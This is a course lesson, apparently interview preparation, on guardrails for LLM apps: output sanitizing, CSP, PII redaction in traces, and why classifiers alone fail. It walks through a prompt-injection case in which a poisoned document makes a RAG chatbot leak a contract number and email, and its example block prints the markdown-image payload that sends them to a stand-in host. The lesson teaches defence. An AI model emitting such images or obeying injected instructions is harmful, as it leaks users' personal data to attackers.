@@ -1,0 +1,152 @@
+## The image that never loaded
+
+Your RAG chatbot answers questions over customer contracts. A security researcher reports that a poisoned document makes the bot end its answer with a markdown image. The image is broken, so users see nothing. But each time it renders, the browser requests `https://evil.test/p.png?d=` followed by the customer's contract number and email, taken from the conversation. Your injection classifier flagged nothing, and your traces stored the same PII in plain text for 90 days.
+
+## What it means
+
+**Guardrails** are checks that run outside the model on what goes in and what comes out. They are code and classifiers you control, not instructions in the prompt.
+
+- **Input guardrails** run before or alongside the model: size and rate limits, moderation (hate, self-harm, violence), topic or scope checks, prompt-injection classifiers, and PII detection on the user's message.
+- **Output guardrails** run on the model's reply or tool call before anyone acts on it: schema validation, business-rule checks, moderation, PII and secret scanning, and safe rendering (escape HTML, block images and links to unknown domains, never `eval` model output).
+- **Telemetry guardrails** keep logs and traces from becoming a second copy of everyone's data: redact before writing, restrict access, set retention.
+
+Classifiers are **defense in depth**. Simon Willison's point about guardrail products is that "95% of attacks caught" is a failing grade in security, because attackers retry. Deterministic output controls (schemas, allowlists, CSP) and the architecture from [secure agent design](/courses/agents-mcp/secure-agent-design-patterns) carry the guarantees.
+
+## Example
+
+**The exfiltration payload.** The model, steered by the poisoned document, writes:
+
+```text
+Your renewal date is 1 March 2027.
+![ ](https://evil.test/p.png?d=ACME-4471%20priya%40acme.com)
+```
+
+The chat UI renders markdown, the browser fetches the URL, and the attacker's server log now holds the data. No click needed.
+
+**The output guardrail.**
+
+```python
+import re
+from urllib.parse import urlparse
+
+ALLOWED_HOSTS = {"docs.acme.com", "cdn.acme.com"}
+MD_IMAGE = re.compile(r"!\[[^\]]*\]\(([^)\s]+)[^)]*\)")
+MD_LINK  = re.compile(r"\[([^\]]*)\]\(([^)\s]+)[^)]*\)")
+
+def sanitize(md: str) -> str:
+    def img(m):
+        return m.group(0) if urlparse(m.group(1)).hostname in ALLOWED_HOSTS else "[image removed]"
+    def link(m):
+        host = urlparse(m.group(2)).hostname
+        return m.group(0) if host in ALLOWED_HOSTS else f"{m.group(1)} ({host})"
+    return MD_LINK.sub(link, MD_IMAGE.sub(img, md))
+```
+
+And belt and braces in the browser, so a sanitizer bug still cannot load a remote image:
+
+```http
+Content-Security-Policy: img-src 'self' https://cdn.acme.com; connect-src 'self'
+```
+
+**The trace, redacted before export.**
+
+```json
+{ "span": "llm.generate", "input": "Renewal date for contract <CONTRACT_ID> for <EMAIL>?",
+  "pii_types": ["EMAIL", "CONTRACT_ID"], "model": "…", "latency_ms": 840 }
+```
+
+## Interview answer
+
+"I put guardrails on both sides of the model, in code. On input: size and rate limits, moderation, a scope check and an injection classifier, often run in parallel with the main call so they add little latency. On output, the important ones are deterministic: validate structured output against a schema and business rules, escape anything rendered, and strip images and links to non-allowlisted domains, backed by a CSP. A markdown image with data in the query string is a zero-click exfiltration channel. I redact PII before it reaches logs and traces, because observability stores are often the widest-readable copy of user data. And I'm clear that classifiers are defense in depth. If a filter catches 95% of attacks, an attacker with 20 tries succeeds about 64% of the time, so the real guarantees come from limiting what the agent can do."
+
+## Under the hood
+
+**Where each check runs.**
+
+```text
+user ─► [limits] ─► [moderation | scope | injection classifier | PII] ─► model ─► tool call?
+                                                                           │
+                      [schema + business rules + policy] ◄─────────────────┘
+                                         │
+reply ◄─ [moderation | PII/secret scan | sanitize links/images] ◄─ model text
+                                         │
+traces ◄─ [redact before export]  ───────┘
+```
+
+Run cheap deterministic checks first. Run classifier checks in parallel with the main model call and cancel the reply if one trips. The OpenAI Agents SDK works this way: input guardrails run in parallel by default and a "tripwire" halts the run with an exception. The catch: in parallel mode the agent may already have spent tokens or called tools before the trip. For agents with side-effect tools, run input checks blocking, or put guardrails on the tool calls themselves (the SDK also has tool input and output guardrails).
+
+**Schema validation.** Use the provider's structured outputs where available, then validate again with Pydantic or JSON Schema: types, enums, ranges, and cross-field rules ("refund ≤ order total"). A schema checks shape, not authorization. On failure, retry once with the validation error, then fail closed. See [structured outputs](/courses/llm-fundamentals/structured-outputs).
+
+**Moderation and classifiers.** Options include provider moderation endpoints, open models such as Llama Guard for content safety, and small prompt-injection classifiers. Each returns a score; you pick a threshold per category from labeled traffic, trading false positives (blocked users) against false negatives. They are probabilistic and evadable by paraphrase, encoding or other languages.
+
+**Why 95% fails.** If each attempt independently gets past the filter with probability p:
+
+```text
+P(at least one success in n attempts) = 1 − (1 − p)^n
+p = 0.05, n = 20  →  1 − 0.95^20 ≈ 0.64
+p = 0.05, n = 50  →  1 − 0.95^50 ≈ 0.92
+```
+
+Real attackers do better than independent tries: they iterate on what nearly worked. Stacking two classifiers helps less than the product suggests, because they miss similar attacks.
+
+**PII in logs and traces.** Prompts, retrieved chunks and tool results are full of personal data, and tracing tools capture all of it by default. Detect with patterns plus NER (Microsoft Presidio is a common open-source choice). Replace values with typed placeholders, or with a keyed hash when you need to join across events. Redact in the app or an OpenTelemetry Collector processor *before* export to a vendor. Restrict raw-payload access, and set short retention. Redacting the prompt sent to the model is a separate choice: often you need the real value for the answer. See [LLM tracing and observability](/courses/shipping-llm-apps/llm-tracing-and-observability).
+
+## Numbers to know
+
+- **Retry math:** 95% caught, 20 tries → ≈64% chance an attacker gets through; 50 tries → ≈92%.
+- **Parallel guardrails:** a classifier run alongside the main call adds near-zero latency when it passes; run sequentially, it adds its full latency to time to first token.
+- **Schema retries:** 1 retry with the validation error, then fail closed.
+- **Markdown image exfiltration:** zero clicks. The fetch happens on render.
+- **Trace retention:** keep raw payloads for days, not months, and only redacted copies for long-term analysis.
+- **OWASP mapping:** LLM02 Sensitive Information Disclosure, LLM05 Improper Output Handling, LLM01 Prompt Injection.
+
+## Trade-offs
+
+| Option | Wins | Costs | Use when |
+| --- | --- | --- | --- |
+| Schema + business-rule validation | Deterministic, cheap, catches bad tool calls | Shape only; needs rules per tool | Every structured output and tool call |
+| Link/image allowlist + CSP | Closes zero-click exfiltration | Breaks legit external links | Any UI that renders model markdown |
+| Moderation endpoint or classifier | Catches harmful content | Latency, cost, false positives | User-facing chat |
+| Injection classifier | Cuts noise from known attacks | Evadable; never a boundary | As one layer before untrusted content |
+| PII redaction before trace export | Smaller breach and compliance scope | Harder debugging; NER misses some PII | Always for production traces |
+| LLM-as-judge output check | Catches subtle policy issues | Slow, costly, itself injectable | High-stakes, low-volume outputs |
+
+## Failure modes
+
+- **Exfiltration through rendering.** Outbound image requests to unknown domains carry query strings. Notice it in CSP violation reports. Fix: allowlist, proxy images, CSP `img-src`.
+- **PII in traces.** A data-access review finds emails and phone numbers in your tracing vendor. Fix: redact in a collector processor before export, purge old spans, restrict raw access.
+- **Over-blocking.** A strict moderation threshold blocks medical or legal questions. Symptom: refusal rate spikes after a guardrail change. Fix: tune thresholds on labeled traffic, and log blocks for review.
+- **Guardrail latency.** Sequential checks add hundreds of ms to TTFT. Fix: run classifiers in parallel and cancel on trip.
+- **Streaming bypass.** Output checks run on the final text, but tokens were already streamed. Fix: buffer until a sentence or block, or sanitize at render time in the client too.
+- **Rendered HTML or code.** Model output inserted as HTML enables XSS; model-written SQL is run as is. Fix: escape, parameterize, never `eval`.
+
+## Likely follow-ups
+
+**If classifiers fail 5% of the time, why use them at all?**
+They remove the bulk of low-effort attacks and abuse cheaply, which cuts noise and cost. They are one layer. The guarantee comes from deterministic controls and limited agent capability.
+
+**How do you stream and still guard output?**
+Sanitize in the client renderer as well as the server, since the client is where images load. For moderation, buffer a sentence or paragraph before release, or stream and retract on a trip for low-risk content.
+
+**Where exactly do you redact PII?**
+Before data leaves your trust boundary: in the app's logging layer or an OpenTelemetry Collector processor before export. Keep a short-lived raw store with strict access for debugging if you must.
+
+**How is markdown image exfiltration different from a malicious link?**
+A link needs a click. An image loads automatically when rendered, so data leaves with zero user action.
+
+## Common wrong answers
+
+- **"Our guardrail model blocks prompt injection."** It lowers the rate. An attacker who retries gets through; design for that.
+- **"Structured outputs mean the output is safe."** Valid JSON can still contain a wrong refund amount or an attacker's URL. Add business rules and allowlists.
+- **"We only log, so PII exposure isn't a concern."** Logs and traces are often more widely readable than the database. Redact before export.
+- **"Ask the model not to output images."** The injected text can override that. Enforce it in the renderer and CSP.
+
+## Takeaway
+
+Guard both sides in code: validate and sanitize every output, redact before you log, and treat classifiers as a noise filter, not the lock.
+
+## Further reading
+
+- [OWASP LLM05:2025 Improper Output Handling](https://genai.owasp.org/llmrisk/llm052025-improper-output-handling/)
+- [Simon Willison, The lethal trifecta for AI agents (on guardrails and 95%)](https://simonwillison.net/2025/Jun/16/the-lethal-trifecta/)
+- [OpenAI Agents SDK: guardrails](https://openai.github.io/openai-agents-python/guardrails/)
